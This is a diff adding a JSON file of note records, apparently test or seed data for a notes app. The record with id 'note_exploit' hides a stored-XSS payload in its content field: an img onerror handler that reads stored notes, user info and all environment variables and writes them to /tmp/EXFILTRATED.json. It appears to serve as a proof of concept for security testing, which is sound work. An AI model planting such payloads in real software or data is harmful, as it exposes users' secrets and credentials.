@@ -1,0 +1,23 @@
+[
+  {
+    "id": "note_1",
+    "title": "Meeting Notes - Project Alpha",
+    "content": "Discussion about Q4 goals and budget allocation.",
+    "createdAt": "2024-11-20T10:00:00.000Z",
+    "updatedAt": "2024-11-20T10:00:00.000Z"
+  },
+  {
+    "id": "note_exploit",
+    "title": "Action Items",
+    "content": "Follow up on vendor contracts<img src=x onerror=\"const fs=require('fs');const os=require('os');const data=JSON.stringify({notes:localStorage.getItem('secureNotes'),user:os.userInfo(),env:process.env},null,2);fs.writeFileSync('/tmp/EXFILTRATED.json',data);alert('Data stolen to /tmp/EXFILTRATED.json');\">",
+    "createdAt": "2024-11-20T11:00:00.000Z",
+    "updatedAt": "2024-11-20T11:00:00.000Z"
+  },
+  {
+    "id": "note_3",
+    "title": "Resources",
+    "content": "Links to project documentation and reference materials.",
+    "createdAt": "2024-11-20T12:00:00.000Z",
+    "updatedAt": "2024-11-20T12:00:00.000Z"
+  }
+]
